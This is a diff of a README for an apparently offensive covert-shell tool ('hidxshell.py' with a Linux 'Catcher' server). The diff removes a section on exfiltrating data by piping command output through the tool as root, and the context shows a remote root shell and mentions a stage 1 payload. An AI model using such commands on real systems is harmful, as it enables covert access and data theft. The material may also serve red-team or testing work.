@@ -8,7 +8,6 @@
     - [Configure WiFi](#configure-wifi)
   - [4. Testing on Target Host](#4-testing-on-target-host)
   - [5. Connecting to the Shell](#5-connecting-to-the-shell)
-  - [6. Exfiltration from Shell (Tool)](#6-exfiltration-from-shell-tool)
   - [6. Automating with a Stage 1 Payload](#6-automating-with-a-stage-1-payload)
 
 ## 1. Getting Started
@@ -125,16 +124,6 @@ You can now enter a command within this Terminal window, and it will execute on 
 $ whoami
 root
 ```
-
-## 6. Exfiltration from Shell (Tool)
-It is possible to utilize the same tool to exfiltrate instead of launch an interactive shell. You will need to launch the commands as root. To do this you simply pipe the output of a desired command:
-
-```bash
-sudo -i # if needed to be root
-ls | python3 hidxshell.py
-```
-No output will be returned, however on the Linux "Catcher" server the data will be returned back.
-
 
 ## 6. Automating with a Stage 1 Payload
 This needs to be launched from a root shell. A standard user with sudo will cause a sudo prompt which may cause issues, to avoid this run sudo before hand if you need a standard user.
